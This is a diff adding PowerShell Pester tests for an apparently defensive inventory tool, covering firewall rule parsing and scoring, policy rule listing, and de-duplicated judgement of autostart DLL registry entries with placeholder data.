+        @{ Case = 'ports and networks'; Text = 'v2.33|Action=Allow|Active=TRUE|Dir=In|Protocol=6|Profile=Domain|Profile=Private|LPort=80|LPort2_10=5000-5010|RA4=LocalSubnet|RA6=LocalSubnet|App=C:\a.exe|Name=x|'; Proto = 'TCP'; Port = '80,5000-5010'; Addr = 'LocalSubnet'; App = 'C:\a.exe'; On = $true; Net = 'Domain, Private' }
+        @{ Case = 'switched off'; Text = 'v2.33|Action=Allow|Active=FALSE|Dir=In|Protocol=1|Name=x|'; Proto = 'ICMPv4'; Port = 'RPC'; Addr = 'Any'; App = ''; On = $false; Net = 'Any' }
+    ) {
+        $r = ConvertFrom-PlFwRuleText -Text $Text
+        $r.Protocol | Should -Be $Proto
+        ($r.LocalPort -join ',') | Should -Be $Port
+        ($r.RemoteAddress -join ',') | Should -Be $Addr
+        $r.App | Should -Be $App
+        $r.Active | Should -Be $On
+        $r.Profile | Should -Be $Net
+        ConvertFrom-PlFwRuleText -Text 'something else' | Should -BeNullOrEmpty
+    }
+    It 'lists only the rules of a policy that let somebody in' {
+        Mock Get-PlRegValues {
+            if ($Path -like 'HKLM\SOFTWARE\Policies\*') {
+                [pscustomobject]@{ Name = '{1}'; Data = 'v2.33|Action=Allow|Active=TRUE|Dir=In|Name=Open|' }
+                [pscustomobject]@{ Name = '{2}'; Data = 'v2.33|Action=Block|Active=TRUE|Dir=In|Name=No|' }
+                [pscustomobject]@{ Name = '{3}'; Data = 'v2.33|Action=Allow|Active=TRUE|Dir=Out|Name=Out|' }
+                [pscustomobject]@{ Name = '{4}'; Data = 'v2.33|Action=Allow|Active=FALSE|Dir=In|Name=Off|' }
+            }
+            else { [pscustomobject]@{ Name = '{5}'; Data = 'v2.33|Action=Allow|Active=TRUE|Dir=In|Protocol=17|LPort=9|' } }
+        }
+        $r = @(Get-PlFwPolicyRules)
+        ($r.Name -join ',') | Should -Be 'Open,{5}'
+        ($r.By -join ',') | Should -Be 'Group Policy,device management'
+    }
+    It 'rates a rule for everything as it rates one of the PC' {
+        $it = New-PlInvItem -Kind 'FirewallRule' -Name 'x' -Location 'here'
+        Add-PlFwRuleReasons -Item $it -Program 'Any' -Port 'Any' -Address 'Any'
+        $it.Score | Should -Be 35
+        $it = New-PlInvItem -Kind 'FirewallRule' -Name 'x' -Location 'here'
+        Add-PlFwRuleReasons -Item $it -Program 'Any' -Port 'Any' -Address 'Unknown'
+        $it.Score | Should -Be 0
+    }
+}
+
+Describe 'Startup content that comes again (1.35.0)' {
+    # R-562. The judgement is made once for the same content, and again as soon as anything it depends on differs.
+    BeforeAll { Initialize-PlState; $script:RowsBefore = (Get-PlRules).asep }
+    AfterAll { (Get-PlRules).asep = $script:RowsBefore }
+    It 'judges it <Times> time(s): <Case>' -ForEach @(
+        @{ Case = 'the same DLL under three class ids'; Hide = $true; Times = 1; Found = @(@('{11111111-1111-1111-1111-111111111111}', 'C:\Windows\System32\a.dll'), @('{22222222-2222-2222-2222-222222222222}', 'C:\Windows\System32\a.dll'), @('{33333333-3333-3333-3333-333333333333}', 'C:\Windows\System32\a.dll')) }
+        @{ Case = 'another DLL'; Hide = $true; Times = 2; Found = @(@('{11111111-1111-1111-1111-111111111111}', 'C:\Windows\System32\a.dll'), @('{22222222-2222-2222-2222-222222222222}', 'C:\Windows\System32\b.dll')) }
+        @{ Case = 'another name, which is part of the judgement'; Hide = $true; Times = 2; Found = @(@('{11111111-1111-1111-1111-111111111111}', 'C:\Windows\System32\a.dll'), @('AnyDesk', 'C:\Windows\System32\a.dll')) }
+        @{ Case = 'a row that lists what is part of Windows too'; Hide = $false; Times = 2; Found = @(@('{11111111-1111-1111-1111-111111111111}', 'C:\Windows\System32\a.dll'), @('{22222222-2222-2222-2222-222222222222}', 'C:\Windows\System32\a.dll')) }
+    ) {
+        (Get-PlRules).asep = @([pscustomobject]@{ id = 'x'; check = 'PERS-ASEP'; label = 'x'; mode = 'subkeys'; kind = 'dll'; names = @('Dll'); keys = @('HKLM\SOFTWARE\Palisade-none'); hideStock = $Hide })
+        $script:RowFound = $Found
+        Mock Get-PlWatchedPlaces { [pscustomobject]@{ Places = @(, @('HKLM\SOFTWARE\Palisade-none', '')); Over = $false } }
+        Mock Get-PlWatchedContent { foreach ($f in $script:RowFound) { [pscustomobject]@{ Key = 'HKLM\SOFTWARE\Palisade-none\' + $f[0]; Name = 'Dll'; Type = 'String'; Data = $f[1]; Suffix = $f[0] } } }
+        Mock Invoke-PlSignaturePrefetch { return }
+        Mock New-PlWatchedItem { return }
+        @(Get-PlWatchedItems).Count | Should -Be 0
+        Should -Invoke New-PlWatchedItem -Times $Times -Exactly
+    }
+    It 'keeps the 32-bit view and the user apart when it names the file' {
+        $e = [pscustomobject]@{ id = 'x'; kind = 'dll'; bare = 'system' }
+        $known = New-PlMap
+        foreach ($k in @('HKLM\SOFTWARE\a', 'HKLM\SOFTWARE\b', 'HKLM\SOFTWARE\WOW6432Node\a', 'HKCU\SOFTWARE\a')) { [void](Get-PlWatchedTargetOnce -Entry $e -Key $k -Data 'palisade-none' -Known $known) }
+        $known.Count | Should -Be 3
+        (Get-PlWatchedTargetOnce -Entry $e -Key 'HKLM\SOFTWARE\WOW6432Node\c' -Data 'palisade-none' -Known $known).Path | Should -Match 'SysWOW64\\palisade-none\.dll$'
+        (Get-PlWatchedTargetOnce -Entry $e -Key 'HKLM\SOFTWARE\c' -Data 'palisade-none' -Known $known).Path | Should -Match 'System32\\palisade-none\.dll$'
     }
 }
